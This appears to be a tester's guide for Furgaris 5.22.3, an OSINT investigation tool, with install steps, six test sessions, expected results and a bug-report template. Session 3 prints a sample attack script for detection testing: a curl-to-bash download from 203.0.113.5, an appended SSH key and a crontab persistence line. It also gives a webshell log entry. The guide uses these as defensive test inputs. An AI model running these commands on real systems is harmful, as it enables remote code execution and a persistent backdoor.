@@ -1,0 +1,173 @@
+# Furgaris 5.22.3 — Tester's guide
+
+*Updated 6 December 2026*
+
+Follow the six test sessions below in order, type exactly the inputs given, and report anything that differs from "What should happen". It takes about 45 minutes, and each session can be done on its own.
+
+## Before you start
+
+- **The link:** [bertosk.github.io/Furgaris/Furgaris.html](https://bertosk.github.io/Furgaris/Furgaris.html) opens Furgaris 5.22.3 in your web browser. Check that the top-left corner says **Furgaris v5.22.3**.
+- **Browser:** a current Chrome, Edge or Firefox on a computer. Phones and tablets are not part of this test.
+- **Made-up data only.** Use the test inputs in this guide or invent your own. Never enter real names, cases, addresses or anything confidential: the web copy does not encrypt what you type.
+- **What the web copy is:** a trial version. It keeps your test cases in this browser only. It has no Security settings, no encryption, no network route and no file saving, and it cannot read other websites. The desktop app has all of these; see the next section.
+- **First screen:** a **Privacy & Security** notice opens. Read it and click **I Understand**.
+- **Language:** test in English first. Session 6 covers Català and Español.
+
+> **The URL Watchlist needs the desktop app.** In the web copy it can only show "Reading web pages needs the Furgaris desktop app". The same goes for the Website Analyzer's page reading and Script Analyzer raw URLs. To test them, install the desktop app (Windows) as described in the next section.
+
+## Get the desktop app (Windows)
+
+The desktop app is Furgaris built with Electron: the same tools, plus page reading, encryption and the Security settings. Everything is downloaded from the Furgaris repository on GitHub.
+
+1. Open the [Furgaris releases page](https://github.com/Bertosk/Furgaris/releases) and find **Furgaris 5.22.3** (marked **Latest**).
+2. Under **Assets**, click `Furgaris-5.22.3-Setup.exe` (149 MB) and `SHA256SUMS.txt` to download them.
+3. Check the download. Open PowerShell in your Downloads folder and run `Get-FileHash .\Furgaris-5.22.3-Setup.exe`.
+    - The hash must be `39D53FA1619B9AF912E6AB9168A75F2F3E3559230C13A52882D336C7A0511847` (PowerShell shows it in capitals; `SHA256SUMS.txt` has it in lower case). If it differs, do not run the file: report it.
+4. Double-click `Furgaris-5.22.3-Setup.exe`. The installer is not code-signed, so Windows may show "Windows protected your PC": click **More info**, then **Run anyway**.
+    - Furgaris installs for your Windows user only and opens. Later, start it from the Start menu: **Furgaris**.
+5. Follow the first screens and click **I Understand** on the privacy notice.
+    - The top bar has a **Security** button with a route badge, **Direct** by default.
+6. After testing, you can remove it in **Settings → Apps → Installed apps → Furgaris → Uninstall**.
+
+Mac and Linux have no installer yet: testers there use the web copy only.
+
+## Test sessions
+
+Each step says what to do, then what should happen. Case numbers and dates on your screen may differ from the examples.
+
+### Session 1 — A case from start to finish (15 min)
+
+1. Open **Cases** and click **+ New Case**. Pick **General Investigation** and click **Continue →**.
+    - The form shows Case Title, Priority, Classification (TLP 2.0), Lead Operator, Description and Tags.
+2. Type the title `TEST — Fake phishing site`, set Priority to **HIGH**, Classification to **TLP:AMBER** and Tags to `test, phishing`. Click **Create Case**.
+    - A message says **Case created: OSINT-0001** (or the next number), and the case opens in **Investigation Task** with 6 tasks.
+3. Tick two tasks in **Tasks**.
+    - Both stay ticked after you open another tab and come back.
+4. Open **Notes**, click **Add** and write `Lookalike domain examp1e-login.test seen in a phishing email`.
+    - The note appears with today's date, and **Log** gains an entry for it.
+5. Open **Report** and click **Export HTML**.
+    - A report opens in a new tab with the case title, the tasks and the note. If nothing opens, allow pop-ups for the site and try again.
+6. Go back to **Cases** and click **Export JSON**.
+    - A `.json` file downloads.
+7. Click **Import JSON** and choose that same file.
+    - A message says the case already existed. Nothing is duplicated.
+8. Reload the page.
+    - The case, its ticked tasks and its note are still there.
+
+### Session 2 — Analyst Tools and Encoder (5 min)
+
+Open **OSINT Tools**, then the tool named in each step. The expected results are exact.
+
+1. **Encoder/Decoder:** choose **Base64**, type `Furgaris test 123` and click **Encode**.
+    - Result: `RnVyZ2FyaXMgdGVzdCAxMjM=`. Click **Swap**, then **Decode**: you get the original text back.
+2. **Analyst Tools → Hash Calculator:** type `abc` and click **Calculate Hashes**.
+    - SHA-256: `ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad`
+    - MD5: `900150983cd24fb0d6963f7d28e17f72`
+3. **Analyst Tools → Defang:** type `https://malware.example.com 192.168.1.10` and click **Defang**.
+    - Result: `hxxps://malware[.]example[.]com 192[.]168[.]1[.]10`. **Refang** turns it back.
+4. **Analyst Tools → Subnet / CIDR Calculator:** type `192.168.1.0/24` and click **Calculate**.
+    - Total hosts 254, first host 192.168.1.1, last host 192.168.1.254, broadcast 192.168.1.255.
+5. **Analyst Tools → Timestamp Converter:** type `1704067200` and click **Convert**.
+    - ISO 8601 (UTC): `2024-01-01T00:00:00.000Z`, day of week Monday.
+
+### Session 3 — Log Triage and Script Analyzer (10 min)
+
+1. **Log Triage:** paste this line and click **Analyze**:
+
+    ```
+    45.134.20.122 - - [05/Jul/2026:15:31:02 +0000] "GET /wp-content/wso.php HTTP/1.1" 404 209 "-" "python-requests/2.31"
+    ```
+
+    - 1 line parsed, 1 flagged IP (45.134.20.122), the path `/wp-content/wso.php` marked as a webshell, and the user agent python-requests/2.31.
+2. With the test case open, click **Save to case**.
+    - The result is added to the case (check its **Log**).
+3. **Script Analyzer:** keep **Paste / Upload** selected, paste this script and click **Run Static Analysis**:
+
+    ```
+    #!/bin/bash
+    curl -s http://203.0.113.5/x.sh | bash
+    echo "ssh-rsa AAAA test" >> ~/.ssh/authorized_keys
+    crontab -l; echo "* * * * * /tmp/x" | crontab -
+    ```
+
+    - Language Bash; the IOCs include the URL `http://203.0.113.5/x.sh` and the IP `203.0.113.5`; a **CRITICAL** finding "curl-to-shell pipe detected" with MITRE T1059.004 and T1105.
+
+### Session 4 — Search, map and log (10 min)
+
+1. **OSINT Search:** type `johndoe`, click **None**, then tick any three sites and click **Launch Search**.
+    - Each ticked site opens in a new tab with `johndoe` in its search. If only one opens, allow pop-ups for the site.
+2. **Entity Canvas:** choose **Domain**, type `examp1e-login.test` and click **Add Node**. Then choose **IP Address**, type `203.0.113.5` and click **Add Node**.
+    - Two nodes appear. Click **Link Mode**, then click one node and the other: a line joins them.
+3. On the canvas, click **Export SVG**.
+    - An `.svg` file downloads and shows both nodes and the link.
+4. **Investigation Log:** type `Testing the log` in the observation box and click **Add**. Then click **Export (.txt)**.
+    - The entry appears with the time, and a `.txt` file downloads containing it.
+
+### Session 5 — What the web copy cannot do (5 min)
+
+These three checks should end in a clear message, not a crash or a blank screen. The messages are listed under "Expected messages and known issues".
+
+1. **Website Analyzer:** type `https://example.com` and click **Analyze Website**.
+    - Results appear after a few seconds. **Fetch method** says *Could not fetch page: Reading web pages needs the Furgaris desktop app*, with a download link. The archive.org lookup still shows a snapshot.
+2. **URL Watchlist:** type `https://example.com` and click **Add**.
+    - The entry shows **ERROR** with the same "needs the desktop app" message.
+3. **Script Analyzer:** choose **Raw URL**, type `https://example.org/s.sh` and confirm the fetch.
+    - A message says the fetch failed because reading web pages needs the desktop app.
+
+### Session 6 — Languages, theme and reload (5 min)
+
+1. Click **CA**, then **ES**, at the top of the page.
+    - Menus, buttons, messages and the tools change language. Note any text left in English (except the tool cards in CLI Toolbox, which are English in all languages).
+2. Click the theme button next to the language buttons.
+    - The page switches between dark and light. Everything stays readable in both.
+3. Reload the page.
+    - The language and theme you chose are kept, and your test case is still there.
+
+## Desktop app tests (Windows, 20 min)
+
+Install the desktop app first, as in "Get the desktop app" above. Use made-up data here too.
+
+1. **Security:** look through the network route options (Direct, Tor (SOCKS5), HTTP proxy) and close the dialog without changing anything.
+2. **URL Watchlist:** add `https://example.com`.
+    - Status **OK**, with a baseline saved. **Check All Now** reports no changes.
+3. **URL Watchlist:** add a large public site you know, such as a news or sports site.
+    - Either **OK**, or **ERROR** with a plain reason such as "The site refused automated reading (HTTP 403)". Both are correct results; a crash, a blank entry or "Proxy failed" is not.
+4. **Website Analyzer:** analyze `https://example.com`.
+    - **Fetch method** says the page was fetched by Furgaris on the Direct route, with a SHA-256 hash.
+5. Repeat Sessions 1 to 3 in the desktop app if you have time. Report desktop results with **Desktop app** in the "Browser and system" line.
+
+## Expected messages and known issues
+
+Do not report these: they are expected in the web copy, or already known and being fixed.
+
+| Where | What you see | Why |
+| --- | --- | --- |
+| URL Watchlist, Website Analyzer page, Script Analyzer raw URL | "Reading web pages needs the Furgaris desktop app…" with a download link | Expected: a web browser does not let a page read other sites. |
+| Website Analyzer | "URLScan lookup unavailable" | Expected in the web copy: urlscan.io does not answer pages opened in a browser. |
+| Website Analyzer, when the page could not be read | Trust signals such as "No author attribution" and an AI score | Known issue: these are guesses from a page that was never read. Being fixed. |
+| Top bar (wide screens) | A **Security** button that does nothing | Known issue: it belongs to the desktop app and should be hidden here. Being fixed. |
+| Cases page, in Català | "El Aquest navegador no pot escriure fitxers…" | Known typo. Being fixed. |
+| CLI Toolbox, in Català or Español | Tool cards in English | Known limit of 5.22. |
+| Any link or report that opens a new tab | Nothing opens | Your browser blocked a pop-up: allow pop-ups for bertosk.github.io. |
+
+## How to report
+
+Send one report per problem, using the template below, as a [GitHub issue](https://github.com/Bertosk/Furgaris/issues/new) or to the person who shared this guide. A report that names the session and step can be checked in minutes.
+
+- **Include:** the session and step number, what you typed, what happened, what you expected, and a screenshot.
+- **Error text:** copy it exactly, or include it in the screenshot.
+- **Leave out:** anything personal. Screenshots should show only test data.
+- **Also welcome:** wording that is unclear, a translation that reads wrong, a button that is hard to find.
+
+```
+**Session and step:** (for example: Session 2, step 3)
+**Browser and system:** (for example: Chrome 143 on Windows 11)
+**Language:** EN / CA / ES
+**What I did:**
+**What happened:**
+**What I expected:**
+**Error message (exact text):**
+**Screenshot:** (attached)
+```
+
+If everything in a session worked, a one-line report helps too, for example: "Session 1: all steps as expected, Firefox 134 on macOS".
